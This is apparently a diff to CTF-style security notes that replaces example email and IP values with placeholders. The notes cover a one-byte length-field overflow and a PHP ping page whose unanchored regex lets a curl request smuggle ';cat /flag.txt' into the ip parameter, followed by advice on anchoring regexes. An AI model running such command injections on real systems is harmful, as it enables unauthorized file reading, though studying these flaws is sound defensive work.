@@ -585,7 +585,7 @@ print(r.text)
 
 # Normal record layout:
 # [email_type][email_len][email_data][ip_type][ip_len][ip_data][level_type][level_len][level_data]
-#   \x01       \x10       <EMAIL-REDACTED>   \x01    \x09   127.0.0.1  \x01       \x01       1
+#   \x01       \x10       user@x.com   \x01    \x09   127.0.0.1  \x01       \x01       1
 
 # Overflow: email is 256 bytes → chr(256) = \x00
 # [email_type][0x00][...256 bytes of attacker data...]
@@ -626,8 +626,8 @@ if (preg_match('/^(\d{1,3}\.){3}\d{1,3}/', $_GET['ip'])) {
 ```
 
 ```bash
-curl "http://target/ping.php?ip=1.1.1.1;cat%20/flag.txt"
-# matches ^1.1.1.1 then executes: ping -c 1 1.1.1.1;cat /flag.txt
+curl "http://target/ping.php?ip=198.51.100.1;cat%20/flag.txt"
+# matches ^198.51.100.1 then executes: ping -c 1 198.51.100.1;cat /flag.txt
 ```
 
 **Key insight:** `^pattern` without `$` only fixes the prefix, not the suffix. Every form of input validation regex must anchor both ends or use `preg_match('/\A...\z/')`. When auditing, grep for `preg_match('/\^` and check that each hit also has `\$/` or `\\z/`. The same bug appears in JavaScript `String.match` and Python `re.match` (which is implicitly left-anchored but not right-anchored).
